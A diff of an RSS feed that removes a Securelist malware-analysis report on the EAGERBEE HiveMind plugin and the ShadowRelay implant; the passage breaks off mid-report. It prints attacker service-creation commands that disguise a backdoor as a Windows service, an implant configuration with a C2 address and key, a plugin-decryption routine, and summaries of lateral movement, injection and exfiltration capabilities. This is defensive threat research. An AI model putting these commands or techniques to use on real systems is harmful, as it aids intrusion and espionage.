@@ -8,377 +8,9 @@
     <docs>http://www.rssboard.org/rss-specification</docs>
     <generator>python-feedgen</generator>
     <language>en</language>
-    <lastBuildDate>Tue, 22 Dec 2026 04:53:01 +0000</lastBuildDate>
-    <pubDate>Tue, 22 Dec 2026 04:53:01 +0000</pubDate>
+    <lastBuildDate>Tue, 22 Dec 2026 09:01:08 +0000</lastBuildDate>
+    <pubDate>Tue, 22 Dec 2026 09:01:08 +0000</pubDate>
     <ttl>60</ttl>
-    <item>
-      <title>From EAGERBEE to PhantomNet 2026: tracing the links between backdoors and the HelloNet campaign in attacks on Russia</title>
-      <link>https://securelist.com/eagerbee-phantomnet-2026-backdoors-hellonet/122145/</link>
-      <description>Introduction Our research began with monitoring the activity of EAGERBEE (also known as Donnect, Thumtais, and HDMan), a modular backdoor that several Chinese-speaking groups, including CoughingDown, Worok, and Obstinate Mogwai, use for cyber-espionage.</description>
-      <content:encoded>&lt;p&gt;&lt;img alt="" decoding="async" src="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02205342/eagerbee-phantomnet-backdoors-hellonet_securelist-featured_1200x600_x2-990x400.jpg" width="300" style="width:auto;height:auto;max-width:100%;max-height:450px;object-fit:contain;display:block;border-radius:4px;" loading="lazy" /&gt;&lt;/p&gt;&lt;h2 id="introduction"&gt;Introduction&lt;/h2&gt;
-&lt;p&gt;Our research began with monitoring the activity of EAGERBEE (also known as Donnect, Thumtais, and HDMan), a modular backdoor that several Chinese-speaking groups, including CoughingDown, Worok, and Obstinate Mogwai, use for cyber-espionage. While analyzing telemetry from dozens of infected hosts in Russia and Belarus, we discovered a previously undocumented EAGERBEE plugin that supports more than 50 commands.&lt;/p&gt;
-&lt;p&gt;Further research showed that in about a third of cases, the attackers deployed the ShadowRelay modular implant alongside EAGERBEE. ShadowRelay, in turn, turned out to be linked to the &lt;a href="https://securelist.com/tr/hellonet-vipnet/120700/" rel="noopener noreferrer" target="_blank"&gt;HelloNet APT campaign&lt;/a&gt;, which we documented earlier. In that campaign, the attackers used a previously unknown toolset launched through the ViPNet update system.&lt;/p&gt;
-&lt;p&gt;As we continued to study HelloNet activity, we found that the campaign used a new version of the PhantomNet modular backdoor (also known as SManager, DOWNTOWN, and CoughingDown Core Module). The attackers used it to install EAGERBEE and ShadowRelay.&lt;/p&gt;
-&lt;p&gt;Key findings from our research:&lt;/p&gt;
-&lt;ul&gt;
-&lt;li&gt;Discovery of HiveMind, a new EAGERBEE plugin that supports several dozen commands and has been used in attacks since at least July 2024.&lt;/li&gt;
-&lt;li&gt;Confirmation that EAGERBEE attacks on Russian organizations began before the backdoor was first publicly reported, and that the version used in these attacks evolved in parallel with the versions seen in campaigns that hit other countries.&lt;/li&gt;
-&lt;li&gt;Identification of two previously undocumented ShadowRelay plugins: a shell plugin and a file plugin.&lt;/li&gt;
-&lt;li&gt;Previously unknown links established between EAGERBEE, ShadowRelay, PhantomNet, and the HelloNet campaign.&lt;/li&gt;
-&lt;li&gt;Reconstruction of the attackers’ post-exploitation activity that relied on the ShadowRelay, HelloBackdoor, and PhantomNet backdoors.&lt;/li&gt;
-&lt;li&gt;Discovery of a new loader, Typhoon Loader.&lt;/li&gt;
-&lt;li&gt;Analysis of the history of PhantomNet’s development, naming, and attribution.&lt;/li&gt;
-&lt;li&gt;Examination of the new version of PhantomNet and its components: the WasmLoader and the updated ExplorerManager and RemoteShell plugins.&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;This report follows the timeline of our investigation. We start with EAGERBEE activity and its new plugin (Phase 1), then move on to the accompanying ShadowRelay implant (Phase 2), trace their overlaps with the HelloNet campaign (Phase 3), and finally take a detailed look at the new version of the PhantomNet backdoor (Phase 4).&lt;/p&gt;
-&lt;h2 id="phase-1-eagerbee-activity-and-a-new-plugin"&gt;Phase 1. EAGERBEE activity and a new plugin&lt;/h2&gt;
-&lt;p&gt;During our daily threat hunting, we found several dozen hosts in Russia and Belarus infected with EAGERBEE. The initial infection vector remains unknown. The attackers placed EAGERBEE in the following paths and registered it as a service:&lt;/p&gt;
-&lt;table&gt;
-&lt;tbody&gt;
-&lt;tr&gt;
-&lt;td&gt;&lt;strong&gt;DLL path&lt;/strong&gt;&lt;/td&gt;
-&lt;td&gt;&lt;strong&gt;Service name&lt;/strong&gt;&lt;/td&gt;
-&lt;td&gt;&lt;strong&gt;Service start command&lt;/strong&gt;&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;С:\Windows\System32\zomnet.dll&lt;/td&gt;
-&lt;td&gt;Ntmssvc&lt;/td&gt;
-&lt;td rowspan="2" style="vertical-align: middle;"&gt;C:\Windows\System32\svchost.exe -k netsvcs&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;C:\Windows\System32\imsman.dll&lt;/td&gt;
-&lt;td&gt;Irmon&lt;/td&gt;
-&lt;/tr&gt;
-&lt;/tbody&gt;
-&lt;/table&gt;
-&lt;p&gt;The file &lt;code&gt;C:\Windows\System32\imsman.dll&lt;/code&gt; (internal module name: &lt;code&gt;zmm_tls_dll_v3.dll&lt;/code&gt;) was compiled on May 8, 2023, at 03:29:39 UTC. It appeared on the infected hosts in November 2025 and used the &lt;em&gt;top.argshipgis[.]com&lt;/em&gt; domain as its C2 server. The library exports the ServiceMain function and is protected with VMProtect, which obfuscates WinAPI calls (without function virtualization) and the control flow. SOLAR 4RAYS researchers &lt;a href="https://rt-solar.ru/solar-4rays/blog/5544/" rel="noopener noreferrer" target="_blank"&gt;described&lt;/a&gt; this persistence method and the module name (&lt;code&gt;zmm_tls*&lt;/code&gt;) back in May 2025. This version of EAGERBEE contains only minor changes.&lt;/p&gt;
-&lt;p&gt;A closer analysis of the telemetry showed that the attackers had used EAGERBEE to launch a previously unknown plugin, which we named EAGERBEE HiveMind.&lt;/p&gt;
-&lt;h3 id="eagerbee-hivemind-plugin"&gt;EAGERBEE HiveMind plugin&lt;/h3&gt;
-&lt;p&gt;We found the new HiveMind DLL plugin in the memory of the &lt;code&gt;C:\Windows\System32\svchost.exe -k netsvcs -s Irmon&lt;/code&gt; process. The module name is &lt;code&gt;puredllHM2x64.dll&lt;/code&gt;, and its build timestamp is April 26, 2022, 02:33:18 UTC. It had no VMProtect protection or control flow obfuscation.&lt;/p&gt;
-&lt;p&gt;The plugin is a DLL that exports the b and &lt;code&gt;Transfile&lt;/code&gt; functions. The b function takes two arguments, which initialize two global variables that the main code does not use. The plugin’s main code is in the &lt;code&gt;Transfile&lt;/code&gt; function, which also takes two arguments:&lt;/p&gt;
-&lt;ol&gt;
-&lt;li&gt;The data buffer received from the EAGERBEE C2 server&lt;/li&gt;
-&lt;li&gt;The length of this buffer&lt;/li&gt;
-&lt;/ol&gt;
-&lt;p&gt;The &lt;code&gt;Transfile&lt;/code&gt; function implements a full-featured, previously undocumented backdoor that supports more than 50 commands, most of which have three or four subcommands each.&lt;/p&gt;
-&lt;h4 id="plugin-interaction-process"&gt;Plugin interaction process&lt;/h4&gt;
-&lt;p&gt;The EAGERBEE implant downloads the plugin from the C2 and processes it in the same way &lt;a href="https://rt-solar.ru/solar-4rays/blog/5544/" rel="noopener noreferrer" target="_blank"&gt;our fellow security researchers described earlier&lt;/a&gt;:&lt;/p&gt;
-&lt;ol&gt;
-&lt;li&gt;The plugin is transmitted over TLS, and the plugin body itself is additionally encrypted.&lt;/li&gt;
-&lt;li&gt;Decryption uses the following XOR-based algorithm:&lt;br/&gt;
-&lt;pre&gt;def transform_bytes(data: bytes) -&amp;gt; bytes:
-    result = bytearray(len(data))
-    for i, b in enumerate(data):
-        result[i] = ((b ^ 0xB2) - (i % 100)) &amp;amp; 0xFF
-    return bytes(result)&lt;/pre&gt;
-&lt;/li&gt;
-&lt;li&gt;Decompression uses zlib.&lt;/li&gt;
-&lt;/ol&gt;
-&lt;p&gt;Once decrypted, the plugin is reflectively loaded into memory, and its entry point is invoked. To do this, EAGERBEE uses the &lt;code&gt;MemoryLoadLibrary&lt;/code&gt; function from the open-source &lt;a href="https://github.com/fancycode/MemoryModule/" rel="noopener noreferrer" target="_blank"&gt;MemoryModule&lt;/a&gt; project. The implant then gets the address of the &lt;code&gt;Transfile&lt;/code&gt; exported function through &lt;code&gt;MemoryGetProcAddress&lt;/code&gt; and starts the interaction process shown below.&lt;/p&gt;
-&lt;div id="attachment_122148" style="width: 1103px;"&gt;&lt;a href="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02162820/eagerbee-phantomnet1.png"&gt;&lt;img alt="How EAGERBEE works with the plugin" aria-describedby="caption-attachment-122148" decoding="async" sizes="auto, (max-width: 1093px) 100vw, 1093px" src="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02162820/eagerbee-phantomnet1.png" srcset="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02162820/eagerbee-phantomnet1.png 1093w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02162820/eagerbee-phantomnet1-280x300.png 280w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02162820/eagerbee-phantomnet1-957x1024.png 957w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02162820/eagerbee-phantomnet1-768x822.png 768w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02162820/eagerbee-phantomnet1-327x350.webp 327w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02162820/eagerbee-phantomnet1-740x792.webp 740w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02162820/eagerbee-phantomnet1-262x280.webp 262w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02162820/eagerbee-phantomnet1-800x856.webp 800w" title="eagerbee-phantomnet1" width="300" style="width:auto;height:auto;max-width:100%;max-height:450px;object-fit:contain;display:block;border-radius:4px;" loading="lazy" /&gt;&lt;/a&gt;&lt;p id="caption-attachment-122148"&gt;How EAGERBEE works with the plugin&lt;/p&gt;&lt;/div&gt;
-&lt;p&gt;First, EAGERBEE prepares the following structure:&lt;/p&gt;&lt;pre&gt;struct zmm_API {
-   QWORD func1_zmm_deflate_enc_and_c2_send;
-   QWORD func2_zmm_c2_recv_data;
-   QWORD func3_zmm_dtor;
-   QWORD func4_zmm_ctor;
-   QWORD func5_ret_0;
-   QWORD gap;
-   QWORD zmm_object; // main EAGERBEE object used for C2 connection
-}&lt;/pre&gt;&lt;p&gt;It then calls the plugin’s &lt;code&gt;Transfile&lt;/code&gt; function, passing a pointer to this structure as the first argument and a special length value of -2 (&lt;code&gt;0xFFFFFFFE&lt;/code&gt;) as the second. When this value is processed, the plugin is initialized and information about the system is sent to the C2. The EAGERBEE implant then enters a command-processing loop, which ends when it receives a zero-length command.&lt;/p&gt;
-&lt;h4 id="eagerbee-hivemind-plugin-commands"&gt;EAGERBEE HiveMind plugin commands&lt;/h4&gt;
-&lt;p&gt;The plugin supports 49 main commands: 0, 1, 2, 3, 4, 12, 13, 14, 16, 17, 18, 19, 20, 21, 22, 24, 25, 26, 27, 28, 29, 30, 34, 35, 36, 37, 38, 40, 41, 42, 43, 44, 45, 46, 506, 507, 508, 509, 510, 511, 512, 513, 514, 515, 516, 517, 518, 519, 520 – or 52 in total if you count the three auxiliary commands.&lt;/p&gt;
-&lt;p&gt;The most notable main commands are:&lt;/p&gt;
-&lt;ul&gt;
-&lt;li&gt;Lateral movement (513, 514, 520): remote code execution on other hosts through WMI and Task Scheduler (with COM API functions), the legacy AT mechanism (513, 514), and a one-time service (520, which is created through direct RPC calls). Commands 513/514 also support their own subcommands: &lt;code&gt;upf&lt;/code&gt; (uploading files to a remote host) and &lt;code&gt;df&lt;/code&gt; (downloading).&lt;/li&gt;
-&lt;li&gt;45: collecting certificate information (subject name, friendly name) from the MY, CA, ROOT, and SPC (Software Publisher Certificate) stores.&lt;/li&gt;
-&lt;li&gt;28: a mini-shell with its own commands for navigating the file system and loading DLLs (&lt;code&gt;cd&lt;/code&gt;, &lt;code&gt;cfc&lt;/code&gt;, &lt;code&gt;ld&lt;/code&gt;, &lt;code&gt;fd&lt;/code&gt;, &lt;code&gt;dd&lt;/code&gt;). All other commands are executed through CreateProcessW, and the process itself terminates after 24 minutes (the timeout is configurable).&lt;/li&gt;
-&lt;li&gt;3: covert, slow exfiltration with delays; if access is denied, raw data is read from disk clusters into the &lt;code&gt;%TEMP%\~raXXXX.tmp&lt;/code&gt; file (the file is not deleted).&lt;/li&gt;
-&lt;li&gt;34: library and process operations: enumerating processes by PID with usernames, modules and threads; dropping/deleting DLLs on the file system; reflectively loading libraries from the C2 server and injecting them into the Power service process (&lt;code&gt;svchost.exe&lt;/code&gt;) through &lt;code&gt;VirtualAllocEx&lt;/code&gt; + &lt;code&gt;WriteProcessMemory&lt;/code&gt;, then calling the &lt;code&gt;ReflectiveLoader&lt;/code&gt; function through &lt;code&gt;CreateRemoteThread&lt;/code&gt;.&lt;/li&gt;
-&lt;li&gt;507/508: a hidden interactive &lt;code&gt;cmd.exe&lt;/code&gt; shell launched with the &lt;code&gt;explorer.exe&lt;/code&gt; token.&lt;/li&gt;
-&lt;li&gt;516: an ephemeral DLL (2MB max, only one at a time) that is loaded into memory and unloaded after N minutes.&lt;/li&gt;
-&lt;li&gt;518: downloading and managing an additional plugin (up to 1MB, no more than one at a time).&lt;/li&gt;
-&lt;li&gt;519: a SOCKS proxy that relays traffic between the C2 server and the target host through the compromised system.&lt;/li&gt;
-&lt;li&gt;12: running a malicious payload with the &lt;code&gt;cmd.exe&lt;/code&gt; token: the payload is saved to &lt;code&gt;%TEMP%\z&lt;/code&gt;, executed, and deleted after 2 seconds, after which the %PUBLIC%\u file is sent to the C2 server and also deleted.&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The remaining commands (0–2, 4, 13–27, 29–33, 35–44, 46, 506, 509–515, 517) handle standard operations: reconnaissance (collecting data on the system, services, registry, network, devices, software, and windows), file operations (searching, deleting, copying, renaming, timestomping, and creating password-protected CAB archives), downloading files from a URL or the C2 server, and power management (42).&lt;br/&gt;
-Three auxiliary plugin management commands:&lt;/p&gt;
-&lt;table&gt;
-&lt;thead&gt;
-&lt;tr&gt;
-&lt;td&gt;&lt;strong&gt;Command&lt;/strong&gt;&lt;/td&gt;
-&lt;td&gt;&lt;strong&gt;Description&lt;/strong&gt;&lt;/td&gt;
-&lt;/tr&gt;
-&lt;/thead&gt;
-&lt;tbody&gt;
-&lt;tr&gt;
-&lt;td&gt;-3 (0xFFFFFFFD)&lt;/td&gt;
-&lt;td&gt;Terminate&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;-2 (0xFFFFFFFE)&lt;/td&gt;
-&lt;td&gt;Initialize the plugin and send system information (through command 506)&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;-1 (0xFFFFFFFF)&lt;/td&gt;
-&lt;td&gt;Not implemented&lt;/td&gt;
-&lt;/tr&gt;
-&lt;/tbody&gt;
-&lt;/table&gt;
-&lt;h4 id="regional-differences-in-eagerbee-implementations"&gt;Regional differences in EAGERBEE implementations&lt;/h4&gt;
-&lt;p&gt;In January 2025, we published &lt;a href="https://securelist.com/eagerbee-backdoor/115175/" rel="noopener noreferrer" target="_blank"&gt;research on EAGERBEE attacks in the Middle East&lt;/a&gt;, where we provided the first description of the plugins used in those attacks. The new EAGERBEE HiveMind plugin differs significantly from those plugins in both its code and its architecture:&lt;/p&gt;
-&lt;table&gt;
-&lt;tbody&gt;
-&lt;tr&gt;
-&lt;td&gt;&lt;strong&gt;EAGERBEE in attacks on the Middle East&lt;/strong&gt;&lt;/td&gt;
-&lt;td&gt;&lt;strong&gt;EAGERBEE in attacks on Russia&lt;/strong&gt;&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td colspan="2" style="text-align: center;"&gt;&lt;strong&gt;Downloading and running plugins&lt;/strong&gt;&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;To load a plugin, the server sends a string followed by a payload known as Plugin Orchestrator.&lt;br/&gt;
-If the received string matches a value hardcoded in the backdoor and unique to each sample, EAGERBEE gets the address of the first exported function in Plugin Orchestrator and calls that.&lt;/td&gt;
-&lt;td&gt;To load a plugin, the server sends it encrypted with a custom XOR algorithm and compressed with zlib.&lt;br/&gt;
-The backdoor uses the MemoryModule project to load the plugin into memory and get the address of the Transfile exported function. It then uses the Transfile function to initialize the plugin and send commands to it.&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td colspan="2" style="text-align: center;"&gt;&lt;strong&gt;Plugin architecture&lt;/strong&gt;&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;A compact orchestrator plugin that loads other specialized plugins (File Manager, Process Manager, Service Manager, Remote Access Manager, and Network Manager)&lt;/td&gt;
-&lt;td&gt;A single monolithic plugin that implements a large number of diverse functions and can load additional modules when needed&lt;/td&gt;
-&lt;/tr&gt;
-&lt;/tbody&gt;
-&lt;/table&gt;
-&lt;p&gt;The figure below shows the differences between the exported functions of EAGERBEE HiveMind and Plugin Orchestrator.&lt;/p&gt;
-&lt;div id="attachment_122187" style="width: 826px;"&gt;&lt;a href="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02223058/exports_eagerbee-EN3.jpg"&gt;&lt;img alt="" aria-describedby="caption-attachment-122187" decoding="async" sizes="auto, (max-width: 816px) 100vw, 816px" src="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02223058/exports_eagerbee-EN3.jpg" srcset="https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02223058/exports_eagerbee-EN3.jpg 816w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02223058/exports_eagerbee-EN3-300x169.jpg 300w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02223058/exports_eagerbee-EN3-768x432.jpg 768w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02223058/exports_eagerbee-EN3-800x450.webp 800w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02223058/exports_eagerbee-EN3-622x350.webp 622w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02223058/exports_eagerbee-EN3-740x416.webp 740w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02223058/exports_eagerbee-EN3-498x280.webp 498w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02223058/exports_eagerbee-EN3-160x90.webp 160w, https://media.kasperskycontenthub.com/wp-content/uploads/sites/43/2026/12/02223058/exports_eagerbee-EN3-480x270.webp 480w" title="exports_eagerbee EN3" width="300" style="width:auto;height:auto;max-width:100%;max-height:450px;object-fit:contain;display:block;border-radius:4px;" loading="lazy" /&gt;&lt;/a&gt;&lt;p id="caption-attachment-122187"&gt;Comparison of exported functions in EAGERBEE plugins&lt;/p&gt;&lt;/div&gt;
-&lt;p&gt;It is also worth noting that although the first reports of EAGERBEE attacks on Russia were only published in &lt;a href="https://rt-solar.ru/solar-4rays/blog/4753/" rel="noopener noreferrer" target="_blank"&gt;late 2024&lt;/a&gt; and &lt;a href="https://rt-solar.ru/solar-4rays/blog/5544/" rel="noopener noreferrer" target="_blank"&gt;May 2025&lt;/a&gt;, the earliest known EAGERBEE sample (MD5: &lt;code&gt;C12F657EFA3FA47E43E2B313A4E28D27&lt;/code&gt;) was deployed by the attackers as early as April 2022 – and it already contained code for the Transfile function. For comparison: the &lt;a href="https://www.elastic.co/security-labs/threat-command/introducing-the-ref5961-intrusion-set" rel="noopener noreferrer" target="_blank"&gt;first public study of EAGERBEE&lt;/a&gt; by Elastic tentatively dates the earliest evidence of activity linked to this backdoor to September 2022. The evidence is related to a targeted campaign against Mongolia that used the Middle Eastern variant, with no mention of the Transfile function.&lt;/p&gt;
-&lt;p&gt;This timeline confirms that the attacks on Russia began before EAGERBEE was first publicly reported, and that the backdoor version used in these attacks evolved in parallel with the versions used in the campaigns abroad. Our telemetry shows that the EAGERBEE HiveMind plugin has been used in attacks on Russian organizations since at least July 2024 and is still in use today – the attackers continue to actively use and improve this tool.&lt;/p&gt;
-&lt;p&gt;A detailed analysis of telemetry from EAGERBEE-infected hosts also showed that in about a third of cases, another modular implant was deployed alongside EAGERBEE: ShadowRelay, which Solar 4RAYS researchers &lt;a href="https://rt-solar.ru/solar-4rays/blog/6328/" rel="noopener noreferrer" target="_blank"&gt;described&lt;/a&gt; in January 2026.&lt;/p&gt;
-&lt;h2 id="phase-2-shadowrelay-implant-and-its-plugins"&gt;Phase 2. ShadowRelay implant and its plugins&lt;/h2&gt;
-&lt;p&gt;ShadowRelay supports additional plugin loading, client and server modes, process injection, and network port reuse. It can also set up communication between infected nodes, including those without direct internet access. Although ShadowRelay was discovered during a period of Obstinate Mogwai activity, the researchers could not definitively link the tool to any known group.&lt;/p&gt;
-&lt;p&gt;While analyzing the available telemetry, we found that a separate loader was used to launch ShadowRelay in July 2025.&lt;/p&gt;
-&lt;h3 id="shadowrelay-loader"&gt;ShadowRelay loader&lt;/h3&gt;
-&lt;p&gt;The loader ran on the infected system as a service named &lt;code&gt;AppMgmt&lt;/code&gt;. Its main purpose is to keep ShadowRelay running uninterrupted.&lt;/p&gt;
-&lt;p&gt;When launched, it enumerates all running processes and checks whether &lt;code&gt;CryptoAxw.exe&lt;/code&gt; is among them. If the process is not found, the loader launches a new ShadowRelay instance with the following command:&lt;/p&gt;&lt;pre&gt;C:\ProgramData\Taxcom\CryptoAxw.exe 078735a8a5c0543205e4&lt;/pre&gt;&lt;p&gt;The extracted configuration of this implant is shown below.&lt;/p&gt;&lt;pre&gt;{
-   "mode": "client",
-   "proto": "tcp",
-   "svri": "5.39.253[.]206",
-   "svrp": 443,
-   "reconnintv": 456,
-   "enctype": "aes",
-   "aeskey": "]zf,.Hso'!x3|ezz/hzHzxa(P=x.bB.r",
-   "rsapubkey": "not set",
-   "rsaprikey": "not set",
-   "antidebug": 1,
-   "autodelete": 0,
-   "autostart": 0,
-   "portreuse": 0,
-   "envpara": "4ce23b0debcf75d43f53",
-   "targetprocess": "",
-   "usehttp": 0,
-   "servicename": "svcsvc",
-   "servicedesc": "OneDrive client application",
-   "beattimeout": 58
-}&lt;/pre&gt;
-&lt;h3 id="shadowrelay-plugins"&gt;ShadowRelay plugins&lt;/h3&gt;
-&lt;p&gt;As noted above, ShadowRelay is a modular backdoor, but no information about its plugins has been openly published until now. During our research, we found two plugins that run directly in memory.&lt;/p&gt;
-&lt;h3 id="shadowrelay-shell-plugin"&gt;ShadowRelay shell plugin&lt;/h3&gt;
-&lt;p&gt;All ShadowRelay plugins must share the same architecture and export three functions:&lt;/p&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;code&gt;plugin_init&lt;/code&gt;: initialization&lt;/li&gt;
-&lt;li&gt;&lt;code&gt;plugin_deinit&lt;/code&gt;: deinitialization&lt;/li&gt;
-&lt;li&gt;&lt;code&gt;plugin_task&lt;/code&gt;: control interface&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;On initialization, the shell plugin creates three channels to handle C2 commands sent through ShadowRelay. By default, all channels use cmd.exe to execute commands, but the plugin also supports several shell types: &lt;code&gt;cmd&lt;/code&gt;, &lt;code&gt;ftp&lt;/code&gt;, &lt;code&gt;telnet&lt;/code&gt;, &lt;code&gt;PowerShell&lt;/code&gt;, &lt;code&gt;Python&lt;/code&gt;, and &lt;code&gt;SSH&lt;/code&gt;.&lt;/p&gt;
-&lt;p&gt;The plugin communicates with the shell process through pipes, so the shell process keeps running and can continuously execute incoming commands.&lt;br/&gt;
-Commands for this plugin have a simple structure:&lt;/p&gt;&lt;pre&gt;&amp;lt;1-byte channel number&amp;gt;&amp;lt;command string&amp;gt;&lt;/pre&gt;&lt;p&gt;If the command string starts with the name (in lowercase) of a supported shell type, the plugin launches a new shell of that type for the selected channel. There is also a special &lt;code&gt;##RRSET&lt;/code&gt; command that terminates the plugin.&lt;/p&gt;
-&lt;h3 id="shadowrelay-file-plugin"&gt;ShadowRelay file plugin&lt;/h3&gt;
-&lt;p&gt;This plugin mainly gives the attackers tools for working with files. It uses the following command structure:&lt;/p&gt;&lt;pre&gt;&amp;lt;2-byte command ID as a string&amp;gt;&amp;lt;JSON with command arguments&amp;gt;&lt;/pre&gt;&lt;p&gt;The table below lists all commands that the file plugin supports.&lt;/p&gt;
-&lt;table&gt;
-&lt;tbody&gt;
-&lt;tr&gt;
-&lt;td&gt;&lt;strong&gt;Command ID&lt;/strong&gt;&lt;/td&gt;
-&lt;td&gt;&lt;strong&gt;Description&lt;/strong&gt;&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;2&lt;/td&gt;
-&lt;td&gt;Returns a directory’s contents and a list of available logical drives. Interestingly, the developers made a typo in the JSON, naming the logical drive list field “drivers” instead of “drives”.&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;3&lt;/td&gt;
-&lt;td&gt;Downloads a file from the C2 server. The command supports chunked file transfer. In addition, if the offset argument is non-zero, the plugin can append data to the file instead of overwriting it entirely.&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;4 or 5&lt;/td&gt;
-&lt;td&gt;Uploads a file or directory to the C2 server.&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;6&lt;/td&gt;
-&lt;td&gt;Renames a file.&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;7&lt;/td&gt;
-&lt;td&gt;Deletes a file.&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;8&lt;/td&gt;
-&lt;td&gt;Runs a file.&lt;/td&gt;
-&lt;/tr&gt;
-&lt;/tbody&gt;
-&lt;/table&gt;
-&lt;p&gt;The command with ID 4 or 5 (two commands were probably merged) uploads a file or directory to the C2 server. If the C2 server requests a directory on the target system, the file plugin packs all of its contents into a &lt;code&gt;.tar&lt;/code&gt; archive. It saves the archive to &lt;code&gt;C:\Windows\Temp\&amp;lt;random&amp;gt;.tar&lt;/code&gt;, where &lt;code&gt;&amp;lt;random&amp;gt;&lt;/code&gt; is a random 10-byte alphanumeric string.&lt;/p&gt;
-&lt;p&gt;There is one limitation: if the target directory contains more than 100 files, the command fails.&lt;/p&gt;
-&lt;p&gt;To run files (command 8), the plugin uses a temporary &lt;code&gt;.bat&lt;/code&gt; file. Once it has the path to the target file, the plugin creates a script at &lt;code&gt;C:\Windows\Temp\&amp;lt;random&amp;gt;.bat&lt;/code&gt;, where the &lt;code&gt;&amp;lt;random&amp;gt;&lt;/code&gt; string is generated the same way as when the &lt;code&gt;.tar&lt;/code&gt; archive is created.&lt;/p&gt;
-&lt;p&gt;This script contains the following code:&lt;/p&gt;&lt;pre&gt;@echo off
-chcp 65001
-start "" /B "&amp;lt;path to target file&amp;gt;"
-del %%0&lt;/pre&gt;&lt;p&gt;The &lt;code&gt;.bat&lt;/code&gt; file is then executed through &lt;code&gt;WinExec&lt;/code&gt; with the command &lt;code&gt;cmd /c call &amp;lt;path to .bat file&amp;gt;&lt;/code&gt;.&lt;/p&gt;
-&lt;h2 id="phase-3-new-links-between-backdoors-and-the-overlap-with-the-hellonet-campaign"&gt;Phase 3. New links between backdoors and the overlap with the HelloNet campaign&lt;/h2&gt;
-&lt;p&gt;A closer look at telemetry from the infected hosts revealed new links between the implants described above and the HelloNet campaign. We also found a new version of the PhantomNet backdoor.&lt;/p&gt;
-&lt;h3 id="links-between-shadowrelay-eagerbee-and-the-hellonet-campaign"&gt;Links between ShadowRelay, EAGERBEE, and the HelloNet campaign&lt;/h3&gt;
-&lt;p&gt;We found a ShadowRelay backdoor sample (MD5: 9466AA6A33EE07D0B3CB4189D439A3CA) that was used from January through May 2026 and had the following configuration:&lt;/p&gt;&lt;pre&gt;{
-"mode": "client",
-"proto": "tcp",
-"svri": "5.39.253[.]206",
-"svrp": 443,
-"reconnintv": 456,
-"enctype": "aes",
-"aeskey": "]zf,.Hso'!x3|ezz/hzHzxa(P=x.bB.r",
-"rsapubkey": "not set",
-"rsaprikey": "not set",
-"antidebug": 1,
-"autodelete": 0,
-"autostart": 0,
-"portreuse": 0,
-"envpara": "4ce23b0debcf75d43f53",
-"targetprocess": "",
-"usehttp": 0,
-"servicename": "svcsvc",
-"servicedesc": "OneDrive client application",
-"beattimeout": 58
-}&lt;/pre&gt;&lt;p&gt;The backdoor was located at the following paths:&lt;/p&gt;&lt;pre&gt;C:\ProgramData\Microsoft\ServerManager\EventMt.exe
-C:\ProgramData\Microsoft\Search\EventMg.exe&lt;/pre&gt;&lt;p&gt;The C2 server specified in the configuration, 5.39.253[.]206, had already appeared in our earlier investigation of the HelloNet campaign – back then, it was used to create a reverse SSH tunnel to the compromised infrastructure.&lt;/p&gt;
-&lt;p&gt;In addition, in May 2026, we found that during a remote access session through ShadowRelay, the attackers had placed an EAGERBEE implant on the compromised system at &lt;code&gt;C:\Windows\System32\zomnet.dll&lt;/code&gt; (MD5: D7078D00009D85CC42AA367635D4DDC4) and registered it as a service with the following commands:&lt;/p&gt;&lt;pre&gt;sc create Ntmssvc binpath= "C:\Windows\System32\svchost.exe -k netsvcs" type= share start= auto displayname= "Network Monitor Serial Service"
-sc description Ntmssvc "Retrieves the serial number of any portable music player connected to your computer."
-sc failure Ntmssvc reset= 0 actions= restart/0
